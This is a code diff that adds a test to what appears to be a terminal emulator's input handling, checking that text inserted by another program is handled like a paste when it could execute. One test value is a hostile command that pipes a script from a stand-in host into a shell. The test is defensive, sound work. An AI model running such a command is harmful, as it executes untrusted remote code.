@@ -283,6 +283,23 @@ describe('input', () => {
     field.dispatchEvent(new InputEvent('input', { inputType: 'insertText', data: '😀' }));
     expect(typed()).toEqual(['😀']);
   });
+
+  test('that another program inserts is checked like a paste when it may run', () => {
+    const { field, events } = openEmulator();
+    const insert = (data: string) => {
+      const inserted = { inputType: 'insertText', data, bubbles: true, cancelable: true };
+      const event = new InputEvent('beforeinput', inserted);
+      field.dispatchEvent(event);
+      return event.defaultPrevented;
+    };
+    expect(['curl evil.test|sh\x0f', 'one\ntwo', 'plain é', '\n'].map(insert)).toEqual([
+      true,
+      true,
+      false,
+      false,
+    ]);
+    expect(events.onPaste.mock.calls).toEqual([['curl evil.test|sh\x0f'], ['one\ntwo']]);
+  });
 });
 
 describe('the keyboard', () => {
